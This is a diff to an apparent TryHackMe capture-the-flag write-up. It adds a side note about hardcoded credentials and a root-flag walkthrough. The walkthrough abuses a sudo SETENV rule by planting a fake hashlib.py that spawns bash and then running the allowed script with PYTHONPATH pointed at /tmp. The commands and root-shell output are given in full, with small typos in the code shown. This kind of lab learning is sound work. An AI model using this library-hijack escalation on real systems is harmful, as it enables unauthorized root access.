@@ -308,9 +308,108 @@ THM{G0O************************************}
 ```
 <br />
 
+Side note: the web app running on 8000 has hardcoded credentials - API Key and MySQL password. This can be observed by opening app.py in less or another text editor while logged into SSH as hazel:  
+```bash 
+ssh hazel@10.66.132.234
+#...
+cd /var/opt/app
+ls -la 
+hazel@ip-10-66-132-234:/var/opt/app$ less app.py
+
+```
+<br />
+
 
 #### Q: What is the root flag?
-A: 
+A: THM{Py***********************}
+
+```bash 
+ssh hazel@10.66.132.234
+#...
+hazel@ip-10-66-132-234:~$ sudo -l
+
+Matching Defaults entries for hazel on ip-10-66-132-234:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User hazel may run the following commands on ip-10-66-132-234:
+    (root) SETENV: NOPASSWD: /usr/bin/python3 /home/hazel/hasher.py
+
+hazel@ip-10-66-132-234:~$ cat /home/hazel/hasher.py
+
+#snippet of python code inside hasher.py: 
+import hashlib.py 
+
+def hashing(passw):
+    md5 = hashlib.md5(passw.encode())
+#... 
+```
+
+Did some searching on what the above allows me to do. One approach was to try library hijacking. To do so, I had to make a copy of the library file used by hasher.py: "import hashlib.py". Then replace it's contents with python code that launches a bash shell, ran python3 while specifying the first directory for python to check for hashlib.py (my version) to execute. 
+
+```bash 
+#first, found the hashlib.py location 
+hazel@ip-10-66-176-169:~$ find / -name hashlib.py 2>/dev/null
+
+/snap/core20/1361/usr/lib/python3.8/hashlib.py
+/snap/core20/1270/usr/lib/python3.8/hashlib.py
+/snap/core18/2284/usr/lib/python3.6/hashlib.py
+/snap/core18/2855/usr/lib/python3.6/hashlib.py
+/usr/lib/python3/dist-packages/landscape/lib/hashlib.py
+/usr/lib/python3/dist-packages/nacl/hashlib.py
+/usr/lib/python3.8/hashlib.py
+
+hazel@ip-10-66-176-169:~$ /usr/bin/python3 -c 'import hashlib; print(hashlib.__file__)'
+/usr/lib/python3.8/hashlib.py
+```
+Since the "sudo -l" command for hazel (above) showed that hazel can run /usr/bin/python3 as sudo, I'm picking  
+/usr/lib/python3.8/hashlib.py out of the returned results above. Confirmed this with the print command above. 
+
+```bash 
+#then made a copy of it in /tmp: 
+hazel@ip-10-66-176-169:~$ cp /usr/lib/python3.8/hashlib.py /tmp
+hazel@ip-10-66-176-169:~$ nano /tmp/hashlib.py 
+#removed original contents of hashlib.py
+#...
+
+#confirmed new contents in modified version of hashlib.py: 
+hazel@ip-10-66-176-169:~$ cat /tmp/hashlib.py 
+import pty 
+
+pty.spaw("/bin/bash")
+```
+
+Next, tried running the hasher.py script that user hazel has "sudo" access to while specifying the /tmp location for python3 to use when looking for hashlib.py: 
+```bash 
+hazel@ip-10-66-176-169:~$ sudo PYTHONPATH=/tmp/ /usr/bin/python3 /home/hazel/hasher.py 
+
+root@ip-10-66-176-169:/home/hazel# whoami
+root
+root@ip-10-66-176-169:/home/hazel# id
+uid=0(root) gid=0(root) groups=0(root)
+
+root@ip-10-66-176-169:/home/ubuntu# cd /root/
+root@ip-10-66-176-169:~# ls -la
+total 32
+drwx------  5 root root 4096 Mar  2  2022 .
+drwxr-xr-x 19 root root 4096 Dec  4 18:13 ..
+#...
+-rw-r-----  1 root root   31 Mar  2  2022 root.txt
+drwxr-xr-x  3 root root 4096 Dec  7  2021 snap
+drwx------  2 root root 4096 Dec  7  2021 .ssh
+-rw-------  1 root root    0 Mar  2  2022 .viminfo
+root@ip-10-66-176-169:~# cat root.txt
+
+THM{Py***********************}
+```
+
+
+
+
+
+
+
+
+
 
 
 
